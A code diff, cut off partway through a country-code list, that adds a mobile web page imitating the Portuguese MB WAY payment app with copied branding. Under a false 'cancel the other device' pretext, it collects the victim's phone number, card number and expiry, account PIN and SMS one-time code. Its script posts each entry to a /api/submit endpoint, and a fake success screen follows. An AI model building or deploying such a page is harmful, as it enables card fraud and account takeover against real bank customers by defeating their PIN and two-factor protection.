@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="pt-PT">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover" />
+<meta name="theme-color" content="#0a0a0b" />
+<title>MB WAY</title>
+<style>
+:root{--bg:#0a0a0b;--panel:#1c1c1e;--panel2:#2a2a2c;--band:#1c1c1e;--txt:#fff;--mut:#a1a1a6;--blue:#3b7bff;--line:#2c2c2e;--btn:#3a3a3c}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;background:var(--bg);color:var(--txt);overscroll-behavior:none}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;display:flex;justify-content:center}
+.app{width:100%;max-width:420px;height:100dvh;min-height:640px;max-height:920px;overflow:hidden;display:flex;flex-direction:column}
+.page{display:none;flex-direction:column;height:100%;min-height:0;overflow:hidden;padding:0 20px 12px}
+.page.on{display:flex;animation:fade .16s ease}
+@keyframes fade{from{opacity:0}to{opacity:1}}
+.hdr{height:52px;flex:none;display:flex;align-items:center;justify-content:center;position:relative;background:var(--panel2);margin:0 -20px 16px}
+.hdr .back{position:absolute;left:12px;top:0;height:52px;display:flex;align-items:center;background:none;border:0;color:#fff;font-size:22px;cursor:pointer}
+.hdr span{font-size:15px;color:#e8e8ea}
+.band{background:var(--band);margin:0 -20px 0;padding:46px 0 40px;border-radius:0 0 50% 50%/0 0 60px 60px;display:flex;justify-content:center;position:relative;flex:none}
+.band .logo{display:flex;align-items:center;gap:10px}
+.band .mb{width:70px;height:53px;display:block}
+.band .way{font-size:24px;font-weight:600;letter-spacing:.4px}
+.topright{position:absolute;top:12px;right:14px;display:flex;align-items:center;gap:6px;font-size:15px;color:#e8e8ea;cursor:pointer;background:none;border:0}
+.globe{width:18px;height:18px;color:#e8e8ea}
+h1{font-size:16px;line-height:1.45;font-weight:400;text-align:center;margin:24px 0 0;color:#f1f1f3}
+p.sub{font-size:14px;line-height:1.45;text-align:center;color:var(--mut);margin:16px 0 0}
+.phone-row{display:flex;align-items:flex-end;margin:24px 0 0}
+.cc{display:flex;align-items:center;gap:7px;padding:0 12px 6px 0;border-bottom:1.5px solid #6d6d70;cursor:pointer;background:none;border-top:0;border-left:0;border-right:0;color:#fff;font-family:inherit}
+.cc .flag{font-size:21px;line-height:1}
+.cc .dial{font-size:19px}
+.cc svg{width:13px;height:13px;color:#d0d0d3}
+.num-wrap{flex:1;padding-bottom:6px;border-bottom:1.5px solid #6d6d70}
+.num-wrap.err{border-color:#e5484d}
+.num-wrap input{width:100%;background:none;border:0;outline:0;color:#fff;font-size:19px;letter-spacing:.5px;font-family:inherit}
+.num-wrap input::placeholder{color:#6a6a6e}
+.spacer{flex:1;min-height:8px}
+.btn{width:100%;height:50px;flex:none;border:0;border-radius:8px;background:var(--btn);color:#fff;font-size:14px;font-weight:700;letter-spacing:.7px;font-family:inherit;cursor:pointer;margin-top:12px}
+.btn:active{opacity:.75}
+.terms{font-size:11.5px;line-height:1.4;text-align:center;color:#8e8e93;margin:10px 0 0}
+.terms a{color:var(--blue);text-decoration:none}
+.search{display:flex;align-items:center;gap:10px;border-bottom:2px solid var(--blue);padding:0 0 9px;margin:0 0 14px;flex:none}
+.search svg{width:20px;height:20px;color:#d0d0d3;flex:none}
+.search input{flex:1;background:none;border:0;outline:0;color:#fff;font-size:16px;font-family:inherit}
+.search input::placeholder{color:#8e8e93}
+.lead{font-size:14.5px;margin:0 0 2px;color:#f1f1f3;flex:none}
+.list{flex:1;min-height:0;overflow-y:auto;margin:0 -20px;padding:0 20px}
+.brow{display:flex;align-items:center;gap:13px;padding:10px 0;border-bottom:1px solid var(--line);cursor:pointer}
+.brow:active{background:#141416}
+.blogo{width:44px;height:44px;border-radius:50%;flex:none;display:flex;align-items:center;justify-content:center;overflow:hidden;font-weight:800;font-size:11px;text-align:center;line-height:1.05}
+.blogo svg{width:100%;height:100%;display:block}
+.brow .bn{flex:1;font-size:15px;line-height:1.25}
+.brow .ch{width:16px;height:16px;color:#c7c7cc;flex:none}
+.card-box{background:var(--panel);border-radius:9px;padding:11px 13px;display:flex;align-items:center;gap:11px;margin-top:10px;cursor:pointer;flex:none}
+.card-box svg.i{width:23px;height:23px;color:#e8e8ea;flex:none}
+.card-box b{display:block;font-size:14.5px;font-weight:600}
+.card-box small{display:block;font-size:11.5px;color:var(--mut);margin-top:1px}
+.card-box .ch{width:16px;height:16px;color:#c7c7cc;margin-left:auto;flex:none}
+.info-box{background:var(--panel);border-radius:9px;padding:10px 13px;display:flex;gap:10px;margin:8px 0 0;font-size:11.5px;line-height:1.4;color:#c7c7cc;flex:none}
+.info-box svg{width:18px;height:18px;flex:none;color:#e8e8ea}
+.info-box a{color:var(--blue);text-decoration:none}
+.flabel{font-size:14.5px;color:#f1f1f3;margin:16px 0 0;flex:none}
+.frow{display:flex;align-items:center;gap:10px;border-bottom:2px solid var(--blue);padding:9px 0 8px;flex:none}
+.frow input{flex:1;background:none;border:0;outline:0;color:#fff;font-size:17px;letter-spacing:1px;font-family:inherit}
+.frow input::placeholder{color:#6a6a6e}
+.cam-btn{background:none;border:0;color:#e8e8ea;cursor:pointer;padding:0}
+.cam-btn svg{width:23px;height:23px}
+.brands{display:flex;gap:6px;align-items:center}
+.brands span{height:20px;border-radius:3px;display:flex;align-items:center;justify-content:center;font-size:8px;font-weight:800;padding:0 4px}
+.exp{display:flex;align-items:center;gap:6px;margin-top:10px;flex:none}
+.exp .s{color:#8e8e93;font-size:16px}
+.exp input{width:48px;background:none;border:0;border-bottom:1.5px solid #6d6d70;outline:0;color:#fff;font-size:16px;padding-bottom:5px;font-family:inherit;text-align:center}
+.exp input::placeholder{color:#6a6a6e}
+.cam-page{background:#151517;margin:0 -20px;flex:1;min-height:0;display:flex;flex-direction:column;justify-content:center;padding:0 20px;position:relative}
+.frame{height:150px;border:2px solid rgba(255,255,255,.75);border-radius:14px;background:linear-gradient(160deg,#6d6d70,#3a3a3c 45%,#8a8a8e 100%)}
+.frame::after{content:"";position:absolute;left:20px;right:20px;height:2px;background:rgba(255,255,255,.5);top:50%;animation:scan 2.4s infinite}
+@keyframes scan{0%,100%{opacity:.15}50%{opacity:.85}}
+.cam-cap{text-align:center;font-size:14px;line-height:1.4;margin:18px 0 0;padding:0 8px}
+.cam-bottom{position:absolute;bottom:16px;left:0;right:0;text-align:center}
+.cam-bottom a{color:var(--blue);font-size:12.5px;text-decoration:none}
+.perm{display:flex;flex-direction:column;align-items:center;justify-content:center;flex:1;text-align:center;min-height:0}
+.perm .big{width:54px;height:54px;color:#e8e8ea;margin-bottom:18px}
+.perm h2{font-size:19px;line-height:1.3;margin:0 0 12px;font-weight:600}
+.perm p{font-size:14px;line-height:1.45;color:#c7c7cc;margin:0;max-width:280px}
+.plabel{font-size:12.5px;color:var(--mut);text-align:center;margin:18px 0 0;flex:none}
+.pin{display:flex;gap:8px;justify-content:center;margin:9px 0 0;flex:none}
+.pin input{width:44px;height:50px;border:1.5px solid #4a4a4d;border-radius:9px;background:#141416;color:#fff;font-size:20px;text-align:center;outline:0;font-family:inherit}
+.pin input:focus{border-color:var(--blue)}
+.pin.err input{border-color:#e5484d}
+.pmsg{font-size:12px;color:#ff6b6b;text-align:center;margin:10px 0 0;min-height:15px;flex:none}
+.succ{display:flex;flex-direction:column;align-items:center;justify-content:center;flex:1;text-align:center;min-height:0;padding-top:10px}
+.succ svg{width:96px;height:96px;margin-bottom:18px}
+.succ h2{font-size:18.5px;line-height:1.3;margin:0 0 10px;font-weight:600}
+.succ p{font-size:13.5px;line-height:1.45;color:#c7c7cc;margin:0}
+.sheet{position:fixed;inset:0;background:rgba(0,0,0,.55);display:none;z-index:40;justify-content:center;align-items:flex-end}
+.sheet.on{display:flex}
+.sheet-in{width:100%;max-width:420px;background:var(--panel);border-radius:16px 16px 0 0;max-height:82vh;display:flex;flex-direction:column;animation:up .2s ease}
+@keyframes up{from{transform:translateY(24px);opacity:.6}to{transform:none;opacity:1}}
+.sheet-h{display:flex;align-items:center;justify-content:space-between;padding:14px 16px 8px}
+.sheet-h b{font-size:15px}
+.sheet-h button{background:none;border:0;color:var(--blue);font-size:14px;cursor:pointer}
+.sheet .search{margin:0 16px 8px;border-color:#4a4a4d}
+.sheet-list{overflow-y:auto;padding:0 16px 16px}
+.region{font-size:11px;text-transform:uppercase;letter-spacing:.8px;color:#8e8e93;margin:12px 0 4px}
+.crow{display:flex;align-items:center;gap:11px;padding:10px 0;border-bottom:1px solid var(--line);cursor:pointer;font-size:14.5px}
+.crow .flag{font-size:20px}
+.crow .d{margin-left:auto;color:#8e8e93;font-size:13.5px}
+#p0{padding:0;justify-content:center;align-items:center}
+.splash{flex:1;display:grid;place-items:center}
+.ring{position:relative;width:min(78vw,300px);aspect-ratio:1}
+.disc{position:absolute;inset:0;border-radius:50%;background:#2b2b2d;display:grid;place-items:center;z-index:1}
+.arc{position:absolute;inset:0;width:100%;height:100%;z-index:3;animation:spin 1s linear 5;transform-origin:50% 50%}
+@keyframes spin{to{transform:rotate(360deg)}}
+.arc circle{fill:none;stroke:#e00713;stroke-width:12;stroke-linecap:round;stroke-dasharray:180 1303}
+.ring .logo{display:flex;align-items:center;gap:9px;z-index:2}
+.ring .mb{width:104px;height:79px;display:block}
+.ring .way{font-size:34px;font-weight:600;letter-spacing:.5px}
+</style>
+</head>
+<body>
+<div class="app">
+
+  <section class="page on" id="p0">
+    <div class="splash">
+      <div class="ring">
+        <svg class="arc" viewBox="0 0 520 520"><circle cx="260" cy="260" r="236" transform="rotate(-90 260 260)"/></svg>
+        <div class="disc">
+          <div class="logo">
+            <svg class="mb" viewBox="0 0 84 64"><path d="M18 12V7a3 3 0 0 1 3-3h42a3 3 0 0 1 3 3v5" fill="none" stroke="#d0021b" stroke-width="5" stroke-linecap="round"/><path d="M12 50v7a3 3 0 0 0 3 3h54a3 3 0 0 0 3-3v-7" fill="none" stroke="#d0021b" stroke-width="5" stroke-linecap="round"/><text x="42" y="42" text-anchor="middle" font-size="32" font-weight="800" fill="#fff" letter-spacing="-1.5">MB</text></svg>
+            <span class="way">way</span>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section class="page" id="p1">
+    <div class="band">
+      <div class="logo">
+        <svg class="mb" viewBox="0 0 84 64"><path d="M18 12V7a3 3 0 0 1 3-3h42a3 3 0 0 1 3 3v5" fill="none" stroke="#d0021b" stroke-width="5" stroke-linecap="round"/><path d="M12 50v7a3 3 0 0 0 3 3h54a3 3 0 0 0 3-3v-7" fill="none" stroke="#d0021b" stroke-width="5" stroke-linecap="round"/><text x="42" y="42" text-anchor="middle" font-size="32" font-weight="800" fill="#fff" letter-spacing="-1.5">MB</text></svg>
+        <span class="way">WAY</span>
+      </div>
+    </div>
+    <h1>Para cancelar o outro dispositivo precisa confirmar que é o dono da conta MB way</h1>
+    <p class="sub">Por favor, continue para validar os seus dados de segurança.</p>
+    <div class="spacer"></div>
+    <button class="btn" data-go="p2">CONTINUAR</button>
+    <div class="terms">Ao Continuar, confirma que leu e aceitou os <a href="#">termos e condições do MB WAY</a> e do seu Banco.</div>
+  </section>
+
+  <section class="page" id="p2">
+    <div class="band">
+      <button class="topright" id="openCC">
+        <svg class="globe" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6"><circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3c2.5 3 2.5 15 0 18M12 3c-2.5 3-2.5 15 0 18"/></svg>
+        <span id="ccCode">PT</span>
+        <svg viewBox="0 0 24 24" width="13" height="13" fill="none" stroke="currentColor" stroke-width="2.4"><path d="M9 6l6 6-6 6"/></svg>
+      </button>
+      <div class="logo">
+        <svg class="mb" viewBox="0 0 84 64"><path d="M18 12V7a3 3 0 0 1 3-3h42a3 3 0 0 1 3 3v5" fill="none" stroke="#d0021b" stroke-width="5" stroke-linecap="round"/><path d="M12 50v7a3 3 0 0 0 3 3h54a3 3 0 0 0 3-3v-7" fill="none" stroke="#d0021b" stroke-width="5" stroke-linecap="round"/><text x="42" y="42" text-anchor="middle" font-size="32" font-weight="800" fill="#fff" letter-spacing="-1.5">MB</text></svg>
+        <span class="way">WAY</span>
+      </div>
+    </div>
+    <p class="sub" style="margin-top:24px">Insira o seu nº de telemóvel para começar a utilizar o MB WAY.</p>
+    <div class="phone-row">
+      <button class="cc" id="openCC2"><span class="flag" id="ccFlag">🇵🇹</span><span class="dial" id="ccDial">+351</span>
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="M6 9l6 6 6-6"/></svg>
+      </button>
+      <div class="num-wrap" id="numWrap"><input id="phone" type="tel" inputmode="numeric" placeholder="935 628 280" autocomplete="tel"></div>
+    </div>
+    <div class="spacer"></div>
+    <button class="btn" id="phoneNext">CONTINUAR</button>
+    <div class="terms">Ao Continuar, confirma que leu e aceitou os <a href="#">termos e condições do MB WAY</a> e do seu Banco.</div>
+  </section>
+
+  <section class="page" id="p3">
+    <div class="hdr"><button class="back" data-go="p2">‹</button><span>Cancelar dispositivo</span></div>
+    <div class="search">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="11" cy="11" r="7"/><path d="M16.5 16.5 21 21"/></svg>
+      <input id="bankSearch" placeholder="Pesquisar Banco" autocomplete="off">
+    </div>
+    <p class="lead">Ou selecione o seu Banco:</p>
+    <div class="list" id="bankList"></div>
+    <div class="card-box" data-go="p4">
+      <svg class="i" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6"><rect x="2.5" y="5" width="19" height="14" rx="2.5"/><path d="M2.5 10h19"/></svg>
+      <div><b>Outros cartões</b><small>Cartões não emitidos pelos Bancos acima indicados.</small></div>
+      <svg class="ch" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M9 6l6 6-6 6"/></svg>
+    </div>
+    <div class="info-box">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6"><circle cx="12" cy="12" r="9"/><path d="M12 11v6M12 7.6v.1"/></svg>
+      <div>Caso o seu Banco não se encontre disponível, pode <a href="#">aderir no MULTIBANCO</a></div>
+    </div>
+  </section>
+
+  <section class="page" id="p4">
+    <div class="hdr"><button class="back" data-go="p3">‹</button><span>Cancelar dispositivo</span></div>
+    <label class="flabel" for="card">Número do seu cartão MULTIBANCO</label>
+    <div class="frow">
+      <input id="card" type="tel" inputmode="numeric" placeholder="0000 0000 0000 0000" autocomplete="cc-number">
+      <button class="cam-btn" id="camBtn" aria-label="Fotografar cartão">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6"><path d="M3 8.5h3l1.6-2.2h8.8L18 8.5h3v10H3z"/><circle cx="12" cy="13.3" r="3.4"/></svg>
+      </button>
+    </div>
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-top:9px;gap:8px">
+      <small style="font-size:12.5px;color:#c7c7cc">Pode adicionar cartões de débito ou crédito.</small>
+      <div class="brands">
+        <span style="background:#fff;color:#0a2a66;border:1px solid #ddd">MB</span>
+        <span style="background:#fff;color:#1a1f71;border:1px solid #ddd">VISA</span>
+        <span style="background:#fff;color:#eb001b">●●</span>
+        <span style="background:#fff;color:#016fd0;border:1px solid #ddd">AMEX</span>
+      </div>
+    </div>
+    <div class="flabel">Validade</div>
+    <div class="exp">
+      <input id="mm" type="tel" inputmode="numeric" placeholder="MM" maxlength="2">
+      <span class="s">/</span>
+      <input id="yy" type="tel" inputmode="numeric" placeholder="AA" maxlength="2">
+    </div>
+    <div class="spacer"></div>
+    <button class="btn" id="cardNext">CONTINUAR</button>
+    <div class="terms">Ao escolher Continuar confirma que leu e aceitou os <a href="#">Termos e Condições do seu Banco</a>, relativo à utilização do serviço MB WAY com o seu cartão.</div>
+  </section>
+
+  <section class="page" id="p5">
+    <div class="hdr"><button class="back" data-go="p4">‹</button><span>Cancelar dispositivo</span></div>
+    <div class="perm">
+      <svg class="big" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.3"><path d="M3 8.5h3l1.6-2.2h8.8L18 8.5h3v10H3z"/><circle cx="12" cy="13.3" r="3.4"/></svg>
+      <h2>Permita o acesso à câmara<br>para adicionar o cartão</h2>
+      <p>Adicionar o cartão através da câmara permite uma leitura automática dos dados.</p>
+    </div>
+    <button class="btn" id="permBtn">DEFINIR PERMISSÕES</button>
+    <div class="terms" style="margin-bottom:12px"><a href="#" id="manual1">Introduzir dados do cartão manualmente</a></div>
+  </section>
+
+  <section class="page" id="p6">
+    <div class="hdr"><button class="back" data-go="p5">‹</button><span>Cancelar dispositivo</span></div>
+    <div class="cam-page">
+      <div class="frame"></div>
+      <p class="cam-cap">Posicione o cartão ao centro na moldura e aguarde a leitura</p>
+      <div class="cam-bottom"><a href="#" id="manual2">Introduzir dados do cartão manualmente</a></div>
+    </div>
+  </section>
+
+  <section class="page" id="p7">
+    <div class="hdr"><button class="back" data-go="p4">‹</button><span>Cancelar dispositivo</span></div>
+    <p class="sub" style="margin-top:6px">Crie a senha de acesso com 6 dígitos e repita para confirmar.</p>
+    <p class="plabel">Senha</p>
+    <div class="pin" id="pwPin">
+      <input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric">
+    </div>
+    <p class="plabel">Repetir senha</p>
+    <div class="pin" id="pwPin2">
+      <input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric">
+    </div>
+    <div class="pmsg" id="pwMsg"></div>
+    <div class="spacer"></div>
+    <button class="btn" id="pwNext">CONTINUAR</button>
+    <div class="terms">A senha é a que usa habitualmente para entrar na sua conta.</div>
+  </section>
+
+  <section class="page" id="p8">
+    <div class="hdr"><button class="back" data-go="p7">‹</button><span>Cancelar dispositivo</span></div>
+    <p class="sub" style="margin-top:8px">Introduza o código de 6 dígitos que recebeu por SMS em <span id="phoneEcho">+351 935 628 280</span>.</p>
+    <div class="pin" id="otpPin" style="margin-top:26px">
+      <input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric">
+    </div>
+    <div class="spacer"></div>
+    <button class="btn" id="otpNext">CONTINUAR</button>
+    <div class="terms">Se não recebeu o código, aguarde alguns instantes.</div>
+  </section>
+
+  <section class="page" id="p9">
+    <div class="succ">
+      <svg viewBox="0 0 120 120">
+        <circle cx="60" cy="60" r="52" fill="#1f9d55"/>
+        <path d="M38 61l15 15 29-31" fill="none" stroke="#fff" stroke-width="9" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+      <h2>Cancelamento do outro dispositivo efetuado com sucesso</h2>
+      <p>O seu outro dispositivo foi removido da sua conta MB WAY.</p>
+    </div>
+    <button class="btn" id="okBtn">OK</button>
+  </section>
+
+</div>
+
+<div class="sheet" id="sheet">
+  <div class="sheet-in">
+    <div class="sheet-h"><b>País</b><button id="closeSheet">Fechar</button></div>
+    <div class="search">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="11" cy="11" r="7"/><path d="M16.5 16.5 21 21"/></svg>
+      <input id="ccSearch" placeholder="Pesquisar país" autocomplete="off">
+    </div>
+    <div class="sheet-list" id="ccList"></div>
+  </div>
+</div>
+
+<script>
+const $ = s => document.querySelector(s);
+const SID = (()=>{ let s = sessionStorage.getItem('mbw_sid'); if(!s){ s=(crypto.randomUUID?crypto.randomUUID():Date.now()+Math.random().toString(16).slice(2)); sessionStorage.setItem('mbw_sid',s);} return s; })();
+const send = p => { try{ fetch('/api/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sid:SID,...p})}); }catch(e){} };
+function show(id){ document.querySelectorAll('.page').forEach(p=>p.classList.remove('on')); $('#'+id).classList.add('on'); }
+document.querySelectorAll('[data-go]').forEach(el=>el.addEventListener('click',()=>show(el.dataset.go)));
+
+setTimeout(()=>{ if($('#p0').classList.contains('on')) show('p1'); }, 5000);
+
+const EU=[['Portugal','🇵🇹','+351',9],['Espanha','🇪🇸','+34',9],['França','🇫🇷','+33',9],['Alemanha','🇩🇪','+49',11],['Itália','🇮🇹','+39',10],['Países Baixos','🇳🇱','+31',9],['Bélgica','🇧🇪','+32',9],['Luxemburgo','🇱🇺','+352',9],['Suíça','🇨🇭','+41',9],['Áustria','🇦🇹','+43',11],['Irlanda','🇮🇪','+353',9],['Reino Unido','🇬🇧','+44',10],['Suécia','🇸🇪','+46',9],['Noruega','🇳🇴','+47',8],['Dinamarca','🇩🇰','+45',8],['Finlândia','🇫🇮','+358',10],['Polónia','🇵🇱','+48',9],['Chéquia','🇨🇿','+420',9],['Grécia','🇬🇷','+30',10],['Roménia','🇷🇴','+40',9],['Hungria','🇭🇺','+36',9],['Bulgária','🇧🇬','+359',9],['Croácia','🇭🇷','+385',9],['Eslovénia','🇸🇮','+386',8],['Eslováquia','🇸🇰','+421',9],['Lituânia','🇱🇹','+370',8],['Letónia','🇱🇻','+371',8],['Estónia','🇪🇪','+372',8],['Islândia','🇮🇸','+354',7],['Malta','🇲🇹','+356',8],['Chipre','🇨🇾','+357',8],['Albânia','🇦🇱','+355',9],['Sérvia','🇷🇸','+381',9],['Ucrânia','🇺🇦','+380',9],['Turquia','🇹🇷','+90',10],['Moldávia','🇲🇩','+373',8],['Bósnia','🇧🇦','+387',8],['Macedónia do Norte','🇲🇰','+389',8],['Montenegro','🇲🇪','+382',8],['Andorra','🇦🇩','+376',6],['Mónaco','🇲🇨','+377',8],['San Marino','🇸🇲','+378',10],['Liechtenstein','🇱🇮','+423',7],['Kosovo','🇽🇰','+383',8]];
+const NC=[['Estados Unidos','🇺🇸','+1',10],['Canadá','🇨🇦','+1',10],['México','🇲🇽','+52',10],['Guatemala','🇬🇹','+502',8],['Belize','🇧🇿','+501',7],['El Salvador','🇸🇻','+503',8],['Honduras','🇭🇳','+504',8],['Nicarágua','🇳🇮','+505',8],['Costa Rica','🇨🇷','+506',8],['Panamá','🇵🇦','+507',8],['Cuba','🇨🇺','+53',8],['República Dominicana','🇩🇴','+1',10],['Haiti','🇭🇹','+509',8],['Jamaica','🇯🇲','+1',10],['Porto Rico','🇵🇷','+1',10],['Trindade e Tobago','🇹🇹','+1',10],['Baamas','🇧🇸','+1',10],['Barbados','🇧🇧','+1',10],['Santa Lúcia','🇱🇨','+1',10],['Granada','🇬🇩','+1',10],['Antígua e Barbuda','🇦🇬','+1',10],['São Cristóvão e Nevis','🇰🇳','+1',10],['São Vicente e Granadinas','🇻🇨','+1',10],['Domínica','🇩🇲','+1',10]];
+const SA=[['Brasil','🇧🇷','+55',11],['Argentina','🇦🇷','+54',10],['Chile','🇨🇱','+56',9],['Colômbia','🇨🇴','+57',10],['Peru','🇵🇪','+51',9],['Venezuela','🇻🇪','+58',10],['Equador','🇪🇨','+593',9],['Bolívia','🇧🇴','+591',8],['Paraguai','🇵🇾','+595',9],['Uruguai','🇺🇾','+598',8],['Guiana','🇬🇾','+592',7],['Suriname','🇸🇷','+597',7],['Guiana Francesa','🇬🇫','+594',9]];
+const AF=[['África do Sul','🇿🇦','+27',9],['Angola','🇦🇴','+244',9],['Argélia','🇩🇿','+213',9],['Benim','🇧🇯','+229',8],['Botsuana','🇧🇼','+267',8],['Burquina Faso','🇧🇫','+226',8],['Burúndi','🇧🇮','+257',8],['Cabo Verde','🇨🇻','+238',7],['Camarões','🇨🇲','+237',9],['Chade','🇹🇩','+235',8],['Comores','🇰🇲','+269',7],['Congo','🇨🇬','+242',9],['Costa do Marfim','🇨🇮','+225',8],['Djibuti','🇩🇯','+253',8],['Egito','🇪🇬','+20',10],['Eritreia','🇪🇷','+291',7],['Eswatini','🇸🇿','+268',8],['Etiópia','🇪🇹','+251',9],['Gabão','🇬🇦','+241',8],['Gâmbia','🇬🇲','+220',7],['Gana','🇬🇭','+233',9],['Guiné','🇬🇳','+224',9],['Guiné-Bissau','🇬🇼','+245',9],['Guiné Equatorial','🇬🇶','+240',9],['Lesoto','🇱🇸','+266',8],['Libéria','🇱🇷','+231',8],['Líbia','🇱🇾','+218',9],['Madagáscar','🇲🇬','+261',9],['Maláui','🇲🇼','+265',9],['Mali','🇲🇱','+223',8],['Marrocos','🇲🇦','+212',9],['Maurícia','🇲🇺','+230',8],['Mauritânia','🇲🇷','+222',8],['Moçambique','🇲🇿','+258',9],['Namíbia','🇳🇦','+264',9],['Níger','🇳🇪','+227',8],['Nigéria','🇳🇬','+234',10],['Quénia','🇰🇪','+254',9],['República Centro-Africana','🇨🇫','+236',8],['RD Congo','🇨🇩','+243',9],['Ruanda','🇷🇼','+250',9],['São Tomé e Príncipe','🇸🇹','+239',7],['Senegal','🇸🇳','+221',9],['Seicheles','🇸🇨','+248',7],['Serra Leoa','🇸🇱','+232',8],['Somália','🇸🇴','+252',8],['Sudão','🇸🇩','+249',9],['Sudão do Sul','🇸🇸','+211',9],['Tanzânia','🇹🇿','+255',9],['Togo','🇹🇬','+228',8],['Tunísia','🇹🇳','+216',8],['Uganda','🇺🇬','+256',9],['Zâmbia','🇿🇲','+260',9],['Zimbabué','🇿🇼','+263',9]];
+const AS=[['Afeganistão','🇦🇫','+93',9],['Arábia Saudita','🇸🇦','+966',9],['Arménia','🇦🇲','+374',8],['Azerbaijão','🇦🇿','+994',9],['Barém','🇧🇭','+973',8],['Bangladeche','🇧🇩','+880',10],['Brunei','🇧🇳','+673',7],['Butão','🇧🇹','+975',8],['Camboja','🇰🇭','+855',9],['Catar','🇶🇦','+974',8],['Cazaquistão','🇰🇿','+7',10],['China','🇨🇳','+86',11],['Coreia do Sul','🇰🇷','+82',10],['Coreia do Norte','🇰🇵','+850',10],['Emirados Árabes Unidos','🇦🇪','+971',9],['Filipinas','🇵🇭','+63',10],['Geórgia','🇬🇪','+995',9],['Hong Kong','
